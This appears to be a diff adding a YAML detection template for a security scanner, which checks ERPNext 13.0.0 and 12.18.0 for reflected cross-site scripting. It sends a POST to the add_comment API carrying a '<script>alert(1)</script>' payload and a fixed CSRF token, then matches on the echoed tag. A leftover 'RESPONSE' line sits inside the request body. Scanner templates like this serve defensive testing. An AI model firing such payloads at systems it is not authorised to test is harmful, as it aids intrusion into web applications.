@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2772
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /api/method/frappe.desk.form.utils.add_comment
+    Headers: "X-Frappe-CSRF-Token: e6532d5e7bef6360c9646d58e0940e8004820db8704ab3dad1d2d875\nX-Frappe-CMD: \nContent-Type: application/x-www-form-urlencoded"
+    PostData: |-
+      reference_doctype=User&reference_name=%3cscript%3ealert(1)%3c%2fscript%3e&content=xsstest&comment_email=Administrator
+      RESPONSE (removed the Stack Trace for better readability):
+    AdditionalParams: ""
+    Remark: 探测请求：注入反射型脚本标记，检查是否原样回显
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: <script>alert(1)
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-79
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - xss
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ERPNext-13.0.0-12.18.0-中的多个XSS漏洞
+    Description: |-
+      Trovent Security GmbH在当前的ERPNext软件版本（13.0.0和12.18.0）中发现了多个跨站点脚本漏洞。攻击者可能利用此攻击来窃取会话cookie，安装JavaScript键盘记录程序等。
+      注入反射型脚本标记，响应原样回显标记即判定（未过滤/未编码）。
+      输出被编码/过滤、上下文为非 HTML 时漏报。
+    Solution: 对输出做 HTML 实体编码；启用 CSP；对输入做过滤。
+    AffectedProducts: ERPNext-13.0.0-12.18.0-中的多个XSS漏洞
+  en:
+    Name: ERPNext-1300-12180-XSS Reflected XSS
+    Description: |-
+      Injects a reflected script marker; the response echoing it verbatim (unfiltered/unencoded) confirms it.
+      Misses when output is encoded/filtered or the context is not HTML.
+    Solution: HTML-encode output; enable CSP; filter input.
+    AffectedProducts: ERPNext-1300-12180-XSS
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/ffoggv
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
